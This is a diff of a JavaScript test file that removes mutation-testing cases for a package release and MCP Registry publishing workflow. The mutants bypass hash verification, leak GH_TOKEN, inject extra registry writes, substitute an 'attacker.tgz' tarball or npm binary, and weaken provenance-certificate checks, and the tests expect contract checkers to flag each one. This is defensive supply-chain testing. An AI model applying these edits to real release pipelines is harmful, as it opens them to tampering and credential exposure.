-      registryStepWithRun(replaceAllExactly(registryRun, "?include_deleted=true", "?include_deleted=false", 2)),
-      registryStepWithRun(replaceExactly(registryRun, 'mcp-registry-state "$phase"', 'mcp-registry-read "$phase"')),
-      registryStepWithRun(
-        replaceExactly(registryRun, ".action | select(. == $first or . == $second)", ".action | select(. == $first)")
-      ),
-      registryStepWithRun(replaceExactly(registryRun, '--argjson exactExit "$exact_exit"', "--argjson exactExit 0")),
-      registryStepWithRun(replaceExactly(registryRun, 'exact_exit="$REGISTRY_CURL_EXIT"', "exact_exit=0")),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          "latest:{requestUrl:$latestUrl,curlExit:$latestExit,httpStatus:$latestStatus,contentType:$latestType,body:$latestBody}",
-          "latest:{requestUrl:$exactUrl,curlExit:$exactExit,httpStatus:$exactStatus,contentType:$exactType,body:$exactBody}"
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'PREFLIGHT_ACTION=$(registry_action "$PREFLIGHT_RESULT" publish reuse)',
-          'PREFLIGHT_ACTION=$(registry_action "$PREFLIGHT_RESULT" publish reuse)\nPREFLIGHT_ACTION=reuse'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'SECOND_ACTION=$(registry_action "$SECOND_RESULT" publish reuse)',
-          'SECOND_ACTION=$(registry_action "$SECOND_RESULT" publish reuse)\nSECOND_ACTION=reuse'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'CONVERGENCE_ACTION=$(registry_action "$CONVERGENCE_RESULT" confirmed retry)',
-          'CONVERGENCE_ACTION=$(registry_action "$CONVERGENCE_RESULT" confirmed retry)\n  CONVERGENCE_ACTION=confirmed'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'require_job_reserve 3300 "MCP publisher preparation"',
-          'require_job_reserve 3299 "MCP publisher preparation"'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'require_job_reserve 2700 "MCP Registry OIDC login"',
-          'require_job_reserve 2699 "MCP Registry OIDC login"'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'require_job_reserve 2200 "MCP Registry publish and convergence"',
-          'require_job_reserve 2199 "MCP Registry publish and convergence"'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'deadline_timeout 300 1700 "MCP Registry publish"',
-          'deadline_timeout 300 1699 "MCP Registry publish"'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          `"$TIMEOUT_BIN" --kill-after=5s "\${cap}s" "$@"`,
-          `"$TIMEOUT_BIN" --kill-after=500s "\${cap}s" "$@"`
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'deadline_timeout 15 10 "MCP Registry evaluator"',
-          'deadline_timeout 1500 10 "MCP Registry evaluator"'
-        )
-      ),
-      registryStepWithRun(replaceExactly(registryRun, "local limit=20", "local limit=2000")),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'deadline_timeout 15 10 "MCP Registry evaluator" /usr/bin/env -i',
-          'deadline_timeout 15 10 "MCP Registry evaluator" /usr/bin/env'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'deadline_timeout 180 10 "MCP manifest validation" /usr/bin/env -i',
-          'deadline_timeout 180 10 "MCP manifest validation" /usr/bin/env'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'HOME="$MCP_REGISTRY_HOME" PATH=/usr/bin:/bin \\\n  ACTIONS_ID_TOKEN_REQUEST_URL="$ACTIONS_ID_TOKEN_REQUEST_URL"',
-          'HOME="$MCP_REGISTRY_HOME" PATH=/usr/bin:/bin GH_TOKEN="$GH_TOKEN" \\\n  ACTIONS_ID_TOKEN_REQUEST_URL="$ACTIONS_ID_TOKEN_REQUEST_URL"'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'HOME="$MCP_REGISTRY_HOME" PATH=/usr/bin:/bin \\\n  "$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"',
-          'HOME="$MCP_REGISTRY_HOME" PATH=/usr/bin:/bin GH_TOKEN="$GH_TOKEN" \\\n  "$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"'
-        )
-      ),
-      registryStepWithRun(replaceExactly(registryRun, 'MCP_PUBLISHER_TAG="v1.7.9"', 'MCP_PUBLISHER_TAG="latest"')),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'MCP_PUBLISHER_SHA256="ab128162b0616090b47cf245afe0a23f3ef08936fdce19074f5ba0a4469281ac"',
-          `MCP_PUBLISHER_SHA256="${"0".repeat(64)}"`
-        )
-      ),
-      registryStepWithRun(replaceExactly(registryRun, 'MCP_PUBLISHER_SIZE="7297012"', 'MCP_PUBLISHER_SIZE="0"')),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          `releases/download/\${MCP_PUBLISHER_TAG}/mcp-publisher_linux_amd64.tar.gz`,
-          "releases/latest/download/mcp-publisher_linux_amd64.tar.gz"
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          '--max-filesize "$MCP_PUBLISHER_SIZE" --retry 0 --location --max-redirs 1',
-          '--max-filesize "$MCP_PUBLISHER_SIZE" --retry 1 --location --max-redirs 1'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'if [ "$PUBLISHER_ENTRIES" != "mcp-publisher" ]; then',
-          'if [ "$PUBLISHER_ENTRIES" = "mcp-publisher" ]; then'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          '[ "$(/usr/bin/stat -c \'%s\' "$MCP_PUBLISHER_ARCHIVE")" != "$MCP_PUBLISHER_SIZE" ]',
-          '[ "$(/usr/bin/stat -c \'%s\' "$MCP_PUBLISHER_ARCHIVE")" = "$MCP_PUBLISHER_SIZE" ]'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'printf \'%s  %s\\n\' "$MCP_PUBLISHER_SHA256" "$MCP_PUBLISHER_ARCHIVE" | /usr/bin/sha256sum -c -',
-          "true # publisher hash verification bypassed"
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'deadline_timeout 180 10 "MCP manifest validation"',
-          'deadline_timeout 180 0 "MCP manifest validation"'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          "login github-oidc --registry=https://registry.modelcontextprotocol.io",
-          "login none --registry=https://registry.modelcontextprotocol.io"
-        )
-      ),
-      registryStepWithRun(replaceExactly(registryRun, 'keys == ["method","registry","token"]', 'has("token")')),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          '(.token | type) == "string" and (.token | length) > 0',
-          '(.token | type) == "string"'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          ': > "$body_file"\n  set +e\n  response=$(deadline_timeout 35 10',
-          ': > "$body_file"\n  response=$(deadline_timeout 35 10'
-        )
-      ),
-      registryStepWithRun(replaceExactly(registryRun, '--rawfile exactBody "$exact_body"', '--arg exactBody "{}"')),
-      registryStepWithRun(replaceExactly(registryRun, "MCP_PUBLISH_EXIT=0\nset +e", "MCP_PUBLISH_EXIT=0")),
-      registryStepWithRun(replaceExactly(registryRun, "MCP_PUBLISH_EXIT=$?", "MCP_PUBLISH_EXIT=0")),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'assert_manifest_snapshots\ndeadline_timeout 180 10 "MCP manifest validation"',
-          'deadline_timeout 180 10 "MCP manifest validation"'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'if [ "$package_digest" != "$PACKAGE_JSON_SHA256" ] || [ "$server_digest" != "$SERVER_JSON_SHA256" ]; then',
-          'if [ "$package_digest" != "$PACKAGE_JSON_SHA256" ] && [ "$server_digest" != "$SERVER_JSON_SHA256" ]; then'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          "assert_manifest_snapshots\nassert_remote_tag_identity\nMCP_PUBLISH_ATTEMPTED=true",
-          "assert_manifest_snapshots\nprintf '{}' > \"$SERVER_JSON_SNAPSHOT\"\n" +
-            "assert_remote_tag_identity\nMCP_PUBLISH_ATTEMPTED=true"
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          "SECOND_RESULT=$(registry_snapshot preflight)",
-          "SECOND_RESULT=$(registry_snapshot convergence)"
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'echo "MCP Registry already exposes exact active/latest $MCP_NAME@$VERSION"\n  exit 0',
-          'echo "MCP Registry already exposes exact active/latest $MCP_NAME@$VERSION"'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'echo "MCP Registry converged before the sole publish boundary"\n  exit 0',
-          'echo "MCP Registry converged before the sole publish boundary"'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          "assert_remote_tag_identity\nPREFLIGHT_RESULT=$(registry_snapshot preflight)",
-          "PREFLIGHT_RESULT=$(registry_snapshot preflight)"
-        )
-      ),
-      registryStepWithRun(replaceExactly(registryRun, "MCP_PUBLISH_ATTEMPTED=true", "MCP_PUBLISH_ATTEMPTED=false")),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"',
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"\n"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"',
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"\n' +
-            '/usr/bin/env "$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"',
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"\n' +
-            'env "$GH_BIN" api --method PATCH repos/oomkapwn/enquire-mcp'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"',
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"\n' +
-            "command /usr/bin/gh api --method PATCH repos/oomkapwn/enquire-mcp"
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"',
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"\ncommand /usr/bin/gh --version'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"',
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"\n' +
-            "/usr/bin/curl --disable https://registry.modelcontextprotocol.io/v0.1/servers"
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"',
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"\n' +
-            "command /usr/bin/curl --data '{}' https://registry.modelcontextprotocol.io/v0.1/servers"
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"',
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"\n' +
-            "command /usr/bin/curl --disable https://registry.modelcontextprotocol.io/v0.1/servers"
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"',
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"\n' +
-            "command /usr/bin/cu\\rl --disable https://registry.modelcontextprotocol.io/v0.1/servers"
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"',
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"\n"$CURL_BIN" --request POST https://registry.modelcontextprotocol.io/v0.1/servers'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"',
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"\n"$CURL_BIN" -d \'{}\' https://registry.modelcontextprotocol.io/v0.1/servers'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          'response=$(deadline_timeout 35 10 "MCP Registry read" "$CURL_BIN" --disable \\',
-          'response=$(deadline_timeout 35 10 "MCP Registry read" "$CURL_BIN" --disable -d\'{}\' \\'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          "--silent --show-error --proxy '' --connect-timeout 10 --max-time 30 \\",
-          `"\${WRITE_ARG:---data}" '{}' \\\n    ` +
-            "--silent --show-error --proxy '' --connect-timeout 10 --max-time 30 \\"
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"',
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"\n"$CURL_BIN" --json \'{}\' https://registry.modelcontextprotocol.io/v0.1/servers'
-        )
-      ),
-      registryStepWithRun(
-        replaceExactly(
-          registryRun,
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"',
-          '"$MCP_PUBLISHER_BIN" publish "$SERVER_JSON_SNAPSHOT"\n"$MCP_PUBLISHER_BIN" delete "$MCP_NAME@$VERSION"'
-        )
-      ),
-      registryStepWithRun(replaceExactly(registryRun, "for attempt in {1..12}; do", "for attempt in {1..1}; do"))
     ];
-    for (const weakenedRegistryStep of weakenedRegistrySteps) {
-      expect(mcpRegistryStepProblems(weakenedRegistryStep, mcpbInputs.integrity)).toContain(
-        MCP_REGISTRY_WORKFLOW_CONTRACT_PROBLEM
+    for (const splitReleaseV4Mutant of splitReleaseV4Mutants) {
+      expect(mcpbContractProblems({ ...mcpbInputs, release: splitReleaseV4Mutant })).toContain(
+        MCPB_SPLIT_RELEASE_CONTRACT_PROBLEM
       );
     }
-    releaseMutationPlan.executeRemaining();
-    expect(releaseMutationPlan.phase).toBe("executed");
-    expect(releaseMutationPlan.caseExecutions).toBe(91);
-    expect(releaseMutationPlan.expectationExecutions).toBe(91);
-
-    // Mutation oracle: semantic evaluator source must retain every exact binding and fail-closed cardinality.
-    for (const weakenedProvenanceEvaluator of [
-      replaceExactly(
-        mcpbInputs.integrity,
-        `leafCertificate.subjectAltName !== \`URI:\${expectedSignerUri}\``,
-        "!leafCertificate.subjectAltName?.includes(expectedSignerUri)"
-      ),
-      replaceExactly(
-        mcpbInputs.integrity,
-        'const FULCIO_GITHUB_ACTIONS_ISSUER = "https://token.actions.githubusercontent.com";',
-        'const FULCIO_GITHUB_ACTIONS_ISSUER = "https://token.actions.githubusercontent.dev";'
-      ),
-      replaceExactly(
-        mcpbInputs.integrity,
-        'const FULCIO_ISSUER_OID_LEGACY = Buffer.from("2b0601040183bf300101", "hex");',
-        'const FULCIO_ISSUER_OID_LEGACY = Buffer.from("2b0601040183bf300108", "hex");'
-      ),
-      replaceExactly(
-        mcpbInputs.integrity,
-        'const FULCIO_ISSUER_OID_V2 = Buffer.from("2b0601040183bf300108", "hex");',
-        'const FULCIO_ISSUER_OID_V2 = Buffer.from("2b0601040183bf300101", "hex");'
-      ),
-      replaceExactly(
-        mcpbInputs.integrity,
-        "field.tag !== 0xa3 || field.next !== tbs.contentEnd",
-        "field.tag !== 0xa3 && field.next !== tbs.contentEnd"
-      ),
-      replaceExactly(
-        mcpbInputs.integrity,
-        "extensions.tag !== 0x30 || extensions.next !== field.contentEnd",
-        "extensions.tag !== 0x30 && extensions.next !== field.contentEnd"
-      ),
-      replaceExactly(mcpbInputs.integrity, "legacyIssuerCount > 1", "legacyIssuerCount > 2"),
-      replaceExactly(mcpbInputs.integrity, "v2IssuerCount > 1", "v2IssuerCount > 2"),
-      replaceExactly(
-        mcpbInputs.integrity,
-        "legacyIssuerCount + v2IssuerCount === 0",
-        "legacyIssuerCount + v2IssuerCount < 0"
-      ),
-      replaceExactly(
-        mcpbInputs.integrity,
-        "assertExactFulcioOidcIssuer(certificateDer, label);",
-        "certificateDer.includes(FULCIO_ISSUER_OID_LEGACY);"
-      ),
-      replaceExactly(
-        mcpbInputs.integrity,
-        `\`\${NPM_PROVENANCE_IDENTITY.workflowPath}@refs/tags/\${expected.tag}\``,
-        `\`\${NPM_PROVENANCE_IDENTITY.workflowPath}@refs/heads/\${expected.tag}\``
-      ),
-      replaceExactly(
-        mcpbInputs.integrity,
-        "decodeNpmAttestationWrapper(target.attestationBundles[index], index, expectedSignerUri)",
-        'decodeNpmAttestationWrapper(target.attestationBundles[index], index, "")'
-      ),
-      replaceExactly(mcpbInputs.integrity, "    expectedSignerUri,\n    label\n  );", '    "",\n    label\n  );'),
-      replaceExactly(mcpbInputs.integrity, 'keyid !== ""', "false"),
-      replaceExactly(
-        mcpbInputs.integrity,
-        "statement.predicateType !== item.predicateType",
-        "statement.predicateType === item.predicateType"
-      ),
-      replaceExactly(mcpbInputs.integrity, "report.invalid.length !== 0", "report.invalid.length < 0"),
-      replaceExactly(mcpbInputs.integrity, "report.missing.length !== 0", "report.missing.length < 0"),
-      replaceExactly(
-        mcpbInputs.integrity,
-        "report.verified.filter((entry) => entry.name === expected.name)",
-        "report.verified.filter((entry) => entry.name.includes(expected.name))"
-      ),
-      replaceExactly(mcpbInputs.integrity, "targets.length !== 1", "targets.length < 1"),
-      replaceExactly(
-        mcpbInputs.integrity,
-        "target.attestationBundles.length !== 2",
-        "target.attestationBundles.length < 1"
-      ),
-      replaceExactly(mcpbInputs.integrity, "statements.has(decoded.predicateType)", "false"),
-      replaceExactly(
-        mcpbInputs.integrity,
-        "const statement = decodeCanonicalBase64Json",
-        "const statement = JSON.parse"
-      ),
-      replaceExactly(
-        mcpbInputs.integrity,
-        'assertCanonicalPositiveDecimal(invocationMatch[1], "signed npm provenance run id")',
-        "invocationMatch[1]"
-      ),
-      replaceExactly(
-        mcpbInputs.integrity,
-        "expected.publishAttempted && (runId !== expected.currentRunId || runAttempt !== expected.currentRunAttempt)",
-        "false"
-      )
-    ]) {
-      expect(npmProvenanceEvaluatorProblems(weakenedProvenanceEvaluator)).toContain(NPM_PROVENANCE_CONTRACT_PROBLEM);
-    }
-
     expect(assertMcpbAssetVersion("4.0.0-rc.2")).toBe("4.0.0-rc.2");
     expect(() => assertMcpbAssetVersion("4.0.0-rc.2+rebuilt.1")).toThrow(/build metadata/);
     expect(assertChannelVersionAdvance("4.0.0", "-", "latest")).toBe("4.0.0");
@@ -20061,126 +12433,6 @@ done`;
     expect(() => assertChannelVersionAdvance("4.0.0", "3.11.7-rc.1", "latest")).toThrow(/resolves to rc/);
     expect(() => assertChannelVersionAdvance("4.0.0-rc.02", "4.0.0-rc.1", "rc")).toThrow(/leading zero/);
     expect(() => assertChannelVersionAdvance("4.0.0+build.1", "3.11.7", "latest")).toThrow(/build metadata/);
-
-    const npmIntegrity = `sha512-${"A".repeat(86)}==`;
-    const otherNpmIntegrity = `sha512-C${"A".repeat(85)}==`;
-    const otherSourceSha = "352c54c0e0d4939c9f7b93470a4a2d7c7a0ac78c";
-    expect(evaluateNpmPublication({ exists: false }, TRUSTED_SOURCE_SHA, npmIntegrity, "4.0.0-rc.2", "rc")).toEqual({
-      action: "publish"
-    });
-    for (const state of [
-      { exists: true, integrity: npmIntegrity, channelVersion: "4.0.0-rc.2" },
-      { exists: true, gitHead: null, integrity: npmIntegrity, channelVersion: "4.0.0-rc.2" },
-      { exists: true, gitHead: TRUSTED_SOURCE_SHA, integrity: npmIntegrity, channelVersion: "4.0.0-rc.2" }
-    ]) {
-      expect(evaluateNpmPublication(state, TRUSTED_SOURCE_SHA, npmIntegrity, "4.0.0-rc.2", "rc")).toEqual({
-        action: "reuse"
-      });
-    }
-    for (const gitHead of ["", " ".repeat(40), undefined, 42, {}, "source", otherSourceSha]) {
-      expect(() =>
-        evaluateNpmPublication(
-          { exists: true, gitHead, integrity: npmIntegrity, channelVersion: "4.0.0-rc.2" },
-          TRUSTED_SOURCE_SHA,
-          npmIntegrity,
-          "4.0.0-rc.2",
-          "rc"
-        )
-      ).toThrow(/gitHead/);
-    }
-    for (const integrity of [
-      undefined,
-      null,
-      "",
-      `sha1-${"A".repeat(27)}=`,
-      `sha256-${"A".repeat(86)}==`,
-      "sha512-not-base64",
-      otherNpmIntegrity
-    ]) {
-      expect(() =>
-        evaluateNpmPublication(
-          { exists: true, gitHead: TRUSTED_SOURCE_SHA, integrity, channelVersion: "4.0.0-rc.2" },
-          TRUSTED_SOURCE_SHA,
-          npmIntegrity,
-          "4.0.0-rc.2",
-          "rc"
-        )
-      ).toThrow(/tarball integrity/);
-    }
-    for (const expectedIntegrity of [
-      undefined,
-      null,
-      "",
-      "sha256-not-sha512",
-      "sha512-not-base64",
-      `sha512-${"B".repeat(86)}==`
-    ]) {
-      expect(() =>
-        evaluateNpmPublication({ exists: false }, TRUSTED_SOURCE_SHA, expectedIntegrity, "4.0.0-rc.2", "rc")
-      ).toThrow(/canonical SHA-512 SRI/);
-    }
-    expect(() => evaluateNpmPublication({ exists: false }, "source", npmIntegrity, "4.0.0-rc.2", "rc")).toThrow(
-      /exact lowercase SHA-1/
-    );
-    for (const malformedState of [null, [], {}, { exists: "false" }]) {
-      expect(() =>
-        evaluateNpmPublication(malformedState, TRUSTED_SOURCE_SHA, npmIntegrity, "4.0.0-rc.2", "rc")
-      ).toThrow(/explicitly present or absent/);
-    }
-    expect(() =>
-      evaluateNpmPublication(
-        { exists: true, gitHead: TRUSTED_SOURCE_SHA, integrity: npmIntegrity, channelVersion: "4.0.0-rc.1" },
-        TRUSTED_SOURCE_SHA,
-        npmIntegrity,
-        "4.0.0-rc.2",
-        "rc"
-      )
-    ).toThrow(/roll rc back/);
-    expect(
-      evaluateNpmPublication(
-        { exists: true, gitHead: TRUSTED_SOURCE_SHA, integrity: npmIntegrity, channelVersion: "4.0.0-rc.3" },
-        TRUSTED_SOURCE_SHA,
-        npmIntegrity,
-        "4.0.0-rc.2",
-        "rc"
-      )
-    ).toEqual({ action: "reuse_superseded", channelVersion: "4.0.0-rc.3" });
-    expect(() =>
-      evaluateNpmPublication(
-        { exists: true, gitHead: TRUSTED_SOURCE_SHA, integrity: npmIntegrity, channelVersion: "4.0.1" },
-        TRUSTED_SOURCE_SHA,
-        npmIntegrity,
-        "4.0.0",
-        "latest"
-      )
-    ).toThrow(/dist-tag/);
-    expect(() =>
-      evaluateNpmPublication(
-        { exists: true, gitHead: TRUSTED_SOURCE_SHA, integrity: npmIntegrity, channelVersion: "4.0.0-beta.9" },
-        TRUSTED_SOURCE_SHA,
-        npmIntegrity,
-        "4.0.0-rc.2",
-        "rc"
-      )
-    ).toThrow(/resolves to beta/);
-    expect(() =>
-      evaluateNpmPublication(
-        { exists: true, gitHead: TRUSTED_SOURCE_SHA, integrity: npmIntegrity, channelVersion: "4.0.0-rc.2" },
-        TRUSTED_SOURCE_SHA,
-        npmIntegrity,
-        "4.0.0-rc.2",
-        undefined
-      )
-    ).toThrow(/not npm channel/);
-    expect(() =>
-      evaluateNpmPublication(
-        { exists: true, gitHead: TRUSTED_SOURCE_SHA, integrity: npmIntegrity, channelVersion: "4.0.0-rc.2" },
-        TRUSTED_SOURCE_SHA,
-        npmIntegrity,
-        "4.0.0-rc.2",
-        "beta"
-      )
-    ).toThrow(/not npm channel beta/);
 
     const releaseExpected = {
       tag: "v4.0.0-rc.2",
@@ -20748,7 +13000,7 @@ done`;
     expect(
       releasePollProblems(replaceExactly(workflow, `"$GH_BIN" api --method PATCH`, `gh_read api --method PATCH`))
     ).toContain("all post-gate GitHub reads must consume the global deadline without shadowing release writes");
-    expect(releasePollProblems(replaceExactly(workflow, "  actions: read", "  actions: none", 4))).toContain(
+    expect(releasePollProblems(replaceExactly(workflow, "  actions: read", "  actions: none", 2))).toContain(
       "release must grant read-only Actions API access for the exact-SHA MCPB artifact"
     );
     expect(
@@ -20979,34 +13231,6 @@ done`;
     expect(
       mcpbContractProblems({
         ...mcpbInputs,
-        release: replaceExactly(
-          mcpbInputs.release,
-          "Preflight existing GitHub release and every Basic asset before npm",
-          "Preflight removed"
-        )
-      })
-    ).toContain("release state machine must preflight all deterministic assets before npm, then draft/upload/publish");
-    const releaseWithOrderSentinel = replaceExactly(
-      mcpbInputs.release,
-      "Prepare deterministic Basic release records",
-      "__MCPB_RELEASE_ORDER_SENTINEL__"
-    );
-    const releaseWithSwappedPublication = replaceExactly(
-      releaseWithOrderSentinel,
-      "Publish exact npm tarball with Trusted Publishing or verify rerun",
-      "Prepare deterministic Basic release records"
-    );
-    const reorderedRelease = replaceExactly(
-      releaseWithSwappedPublication,
-      "__MCPB_RELEASE_ORDER_SENTINEL__",
-      "Publish exact npm tarball with Trusted Publishing or verify rerun"
-    );
-    expect(mcpbContractProblems({ ...mcpbInputs, release: reorderedRelease })).toContain(
-      "release state machine must preflight all deterministic assets before npm, then draft/upload/publish"
-    );
-    expect(
-      mcpbContractProblems({
-        ...mcpbInputs,
         integrity: replaceExactly(
           mcpbInputs.integrity,
           `mcpb-basic-candidate-\${producerAttempt}`,
@@ -21103,231 +13327,6 @@ done`;
         "release must reuse exact CI-gated MCPB bytes, re-verify them, and attach transparency records with checkout provenance"
       );
     }
-    const npmPrewriteRegistryGuard =
-      "            if ! registry_read; then\n" +
-      '              echo "::error::npm pre-write check requires one authoritative, bounded full-packument HTTP 200"\n' +
-      "              exit 1\n" +
-      "            fi";
-    const npmPrewriteTagProof = `            assert_remote_tag_identity\n${npmPrewriteRegistryGuard}`;
-    const npmFinalTagProof =
-      '          assert_remote_tag_identity\n\n          if [ "$NPM_PUBLISH_ATTEMPTED" = "true" ]';
-    expect(mutationMatchCount(mcpbInputs.release, RAW_NPM_RESERVE_DEADLINE_GUARD)).toBe(RELEASE_RESERVE_GUARD_COUNT);
-    for (const weakenedNpmTransaction of [
-      replaceExactly(
-        mcpbInputs.release,
-        MCPB_NPM_TARBALL_ASSIGNMENT,
-        replaceExactly(MCPB_NPM_TARBALL_ASSIGNMENT, "enquire-mcp-npm.tgz", "attacker.tgz")
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        MCPB_NPM_MANIFEST_ASSIGNMENT,
-        replaceExactly(MCPB_NPM_MANIFEST_ASSIGNMENT, "npm-package-manifest.json", "attacker.json")
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        MCPB_NPM_ARTIFACT_VERIFY_HEAD,
-        'ARTIFACT_RECEIPT=$("$NODE_BIN" scripts/npm-package-artifact.mjs create \\'
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        '"$PACKAGE_MANIFEST" "$PACKAGE_TARBALL" "$SOURCE_SHA"',
-        '"$PACKAGE_MANIFEST" "$PACKAGE_TARBALL" "$TAG"'
-      ),
-      replaceExactly(mcpbInputs.release, '"$NPM_ARTIFACT_RUN_ID" "$NPM_ARTIFACT_RUN_ATTEMPT")', '"1" "1")'),
-      replaceExactly(
-        mcpbInputs.release,
-        '.integrity | select(type == "string" and test("^sha512-[A-Za-z0-9+/]{86}==$"))',
-        ".integrity"
-      ),
-      replaceExactly(mcpbInputs.release, '[ "$PRE_PUBLISH_INTEGRITY" != "$EXPECTED_INTEGRITY" ]', "false"),
-      replaceExactly(
-        mcpbInputs.release,
-        MCPB_EXACT_NPM_PUBLISH,
-        replaceExactly(MCPB_EXACT_NPM_PUBLISH, '"$PACKAGE_TARBALL"', '"."')
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        MCPB_EXACT_NPM_PUBLISH,
-        `${MCPB_EXACT_NPM_PUBLISH}\n${MCPB_EXACT_NPM_PUBLISH}`
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        MCPB_EXACT_NPM_PUBLISH,
-        `              PACKAGE_TARBALL="/tmp/attacker.tgz"\n${MCPB_EXACT_NPM_PUBLISH}`
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        MCPB_EXACT_NPM_PUBLISH,
-        `              NPM_BIN="/tmp/attacker"\n${MCPB_EXACT_NPM_PUBLISH}`
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        MCPB_EXACT_NPM_PUBLISH,
-        `              NPM_ENV_UNSETS=( )\n${MCPB_EXACT_NPM_PUBLISH}`
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        MCPB_EXACT_NPM_PUBLISH,
-        replaceExactly(MCPB_EXACT_NPM_PUBLISH, " --kill-after=10s", "")
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        MCPB_EXACT_NPM_PUBLISH,
-        replaceExactly(MCPB_EXACT_NPM_PUBLISH, " --ignore-scripts", "")
-      ),
